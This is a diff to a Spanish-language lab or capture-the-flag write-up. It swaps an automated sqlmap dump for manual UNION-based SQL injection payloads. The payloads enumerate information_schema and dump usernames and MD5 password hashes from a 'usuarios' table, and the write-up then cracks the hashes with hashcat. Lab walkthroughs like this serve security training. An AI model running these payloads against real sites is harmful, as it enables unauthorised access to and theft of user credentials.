@@ -97,13 +97,15 @@ Probando el parámetro de búsqueda se confirma una **inyección SQL UNION-based
 
 ![](<imagenes/apolos_05_sqli_busqueda.png>)
 
-Se extrae la tabla completa de usuarios con **sqlmap**. Las contraseñas están almacenadas en **MD5**:
+Se enumera y extrae la tabla de usuarios **manualmente**, inyectando `UNION SELECT` directamente en el parámetro `q` del buscador (sin herramientas automatizadas): primero se obtiene el nombre de la tabla desde `information_schema.tables`, después sus columnas desde `information_schema.columns`, y por último se vuelcan los valores de `username` y `password`. Las contraseñas están almacenadas en **MD5**:
 
-```bash
-sqlmap -u "http://172.17.0.2/search.php?q=test" --dump -T usuarios
+```sql
+' UNION SELECT table_name,2,3,4 FROM information_schema.tables WHERE table_schema=database()-- -
+' UNION SELECT column_name,2,3,4 FROM information_schema.columns WHERE table_name='usuarios'-- -
+' UNION SELECT username,password,3,4 FROM usuarios-- -
 ```
 
-![](<imagenes/apolos_06_dump_usuarios.png>)
+![](<imagenes/apolos_06_union_dump.png>)
 
 Se crackean los hashes con **hashcat**, obteniendo las contraseñas de `admin` y `luisillo`:
 
